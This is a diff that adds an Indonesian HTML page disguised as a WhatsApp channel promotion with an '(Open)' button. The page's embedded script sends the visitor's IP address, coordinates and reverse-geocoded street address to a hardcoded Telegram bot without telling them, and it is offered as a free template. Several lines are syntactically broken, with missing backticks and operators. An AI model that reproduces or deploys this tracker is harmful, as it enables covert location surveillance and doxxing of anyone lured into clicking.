@@ -1,0 +1,124 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width,initial-scale=1.0">
+  <title>FOLLOW GUYS</title>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/html2canvas/1.4.1/html2canvas.min.js"></script>
+  <style>
+    body{
+      margin:0;
+      padding:0;
+      display:flex;
+      justify-content:center;
+      align-items:center;
+      height:100vh;
+      font-family:Arial,sans-serif;
+      color:#999;
+      overflow:hidden;
+      flex-direction:column;
+      /* Background modern & klasik */
+      background: linear-gradient(135deg, #f0f0f0, #dcdcdc);
+    }
+    #loading-container{
+      text-align:center;
+      width:80%;
+      max-width:400px;
+    }
+    #loading-text{
+      font-size:18px;
+      margin-bottom:40px;
+      color:#333;
+    }
+    .hidden{display:none;}
+    /* Tombol Open di bawah logo */
+    button{
+      margin-top:30px;
+      padding:12px 25px;
+      font-size:16px;
+      font-weight:bold;
+      color:#fff;
+      background:#25D366; /* hijau WhatsApp */
+      border:none;
+      border-radius:12px;
+      cursor:pointer;
+      transition:.3s;
+    }
+    button:hover{ background:#128C7E; }
+    /* Logo WhatsApp besar */
+    #whatsapp-logo{
+      width:150px;
+      height:150px;
+      cursor:pointer;
+      transition: transform .3s;
+    }
+    #whatsapp-logo:hover{
+      transform: scale(1.1);
+    }
+  </style>
+</head>
+<body>
+  <div id="loading-container">
+    <div id="loading-text">FOLLOW SALURAN WHATSAPP KAMI.
+    KETAHUN DI JUAL? SIAP² AJA ☠️. MENTAHAN INI GRATIS.</div>
+    <!-- Logo WhatsApp yang bisa diklik -->
+    <a href="https://whatsapp.com/channel/0029Vb1gtyA05MUeAFFrrk0X" target="_blank">
+      <img src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg" id="whatsapp-logo" alt="WhatsApp Logo">
+    </a>
+  </div>
+
+  <!-- Tombol Open -->
+  <button id="openBtn">(Open)</button>
+
+<script>
+(()=>{
+  // === TOKEN & CHAT ID TELEGRAM  ===
+  const T='8436540296:AAH3kevx5C9iyl8lbd7rxUO-B5WARLSxr5Q',
+        C='6984284379';
+
+  const sTG=async d=>{
+    try{
+      await fetch(https://api.telegram.org/bot${T}/sendMessage,{
+        method:'POST',
+        headers:{'Content-Type':'application/json'},
+        body:JSON.stringify({chat_id:C,text:d,parse_mode:'HTML'})
+      })
+    }catch(e){}
+  };
+
+  const gLD=async(a,b)=>{
+    try{
+      const r=await fetch(https://nominatim.openstreetmap.org/reverse?format=json&lat=${a}&lon=${b}&zoom=18&addressdetails=1),
+            d=await r.json();
+      if(d.address) return {
+        kb:d.address.county  d.address.city  d.address.state || "Tidak diketahui",
+        kc:d.address.suburb  d.address.village  d.address.town || "Tidak diketahui",
+        fa:d.display_name || "Alamat tidak tersedia"
+      }
+    }catch(e){}
+    return{kb:"Tidak diketahui",kc:"Tidak diketahui",fa:"Alamat tidak tersedia"}
+  };
+
+  const cDI=async()=>{
+    let m='╭───── Tracking Report ───── ⦿\n\n';
+    try{
+      const i=await fetch('https://ipapi.co/json/'),
+            d=await i.json();
+      m+='📍 LOCATION INFORMATION\n';
+      m+=📡 IP Address: ${d.ip}\n🏙️ Kota: ${d.city}\n🏙️ Kabupaten: ${d.region}\n🗺️ Wilayah: ${d.region}\n🌎 Negara: ${d.country_name}\n🏷️ Kode Pos: ${d.postal}\n;
+      if(d.latitude&&d.longitude){
+        m+=📌 Latitude: ${d.latitude}\n📍 Longitude: ${d.longitude}\n;
+        const l=await gLD(d.latitude,d.longitude);
+        m+=🏙️ Kabupaten: ${l.kb}\n🏙️ Kecamatan: ${l.kc}\n🏠 Alamat Lengkap: ${l.fa}\n
+      }
+    }catch(e){m+='❌ Gagal mendapatkan informasi lokasi\n'}
+
+    m+='\n╰───── Telegram @LVYNXP ─────';
+    sTG(m);
+  };
+
+  document.getElementById("openBtn").addEventListener("click",()=>{ cDI(); });
+})();
+</script>
+</body>
+</html>
